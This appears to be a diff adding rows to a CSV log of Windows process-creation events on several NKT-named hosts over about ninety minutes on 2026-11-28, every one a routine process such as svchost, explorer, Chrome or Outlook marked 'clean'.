+2026-11-28T03:18:50Z,NKT-HQ-PC03,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:19:13Z,NKT-HQ-PC03,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T03:19:36Z,NKT-CAV-PC01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T03:20:04Z,NKT-HQ-PC07,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:21:47Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:22:18Z,NKT-HQ-PC03,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T03:26:26Z,NKT-FS01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:26:52Z,NKT-ML4-PC02,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T03:28:43Z,NKT-HQ-PC03,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T03:30:43Z,NKT-FS01,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T03:37:13Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:41:18Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:41:55Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:43:14Z,NKT-FS01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T03:45:27Z,NKT-HQ-PC03,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T03:46:11Z,NKT-HQ-PC07,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T03:53:18Z,NKT-CAV-PC01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T03:54:24Z,NKT-HQ-PC07,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:56:08Z,NKT-FS01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T03:57:12Z,NKT-HQ-PC07,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T03:58:14Z,NKT-CAV-PC01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T03:59:34Z,NKT-HQ-PC03,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:04:07Z,NKT-HQ-PC07,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:04:36Z,NKT-CAV-PC01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:06:29Z,NKT-ML4-PC02,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:07:20Z,NKT-FS01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:09:01Z,NKT-ML4-PC02,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:09:28Z,NKT-FS01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:09:38Z,NKT-FS01,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:14:47Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:15:01Z,NKT-CAV-PC01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:16:23Z,NKT-HQ-PC07,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:19:54Z,NKT-FS01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:20:37Z,NKT-HQ-PC07,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:22:02Z,NKT-FS01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:26:59Z,NKT-HQ-PC07,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:29:22Z,NKT-CAV-PC01,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:31:49Z,NKT-FS01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:35:08Z,NKT-CAV-PC01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:36:00Z,NKT-CAV-PC01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:40:53Z,NKT-FS01,process_created,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\explorer.exe,OUTLOOK.EXE,,,clean
+2026-11-28T04:41:13Z,NKT-ML4-PC02,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:43:06Z,NKT-CAV-PC01,process_created,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\explorer.exe,chrome.exe,,,clean
+2026-11-28T04:45:29Z,NKT-HQ-PC03,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:47:56Z,NKT-HQ-PC07,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
+2026-11-28T04:50:07Z,NKT-HQ-PC03,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:56:17Z,NKT-FS01,process_created,C:\Windows\explorer.exe,C:\Windows\explorer.exe,explorer.exe,,,clean
+2026-11-28T04:59:15Z,NKT-FS01,process_created,C:\Windows\System32\svchost.exe,C:\Windows\System32\services.exe,svchost.exe,,,clean
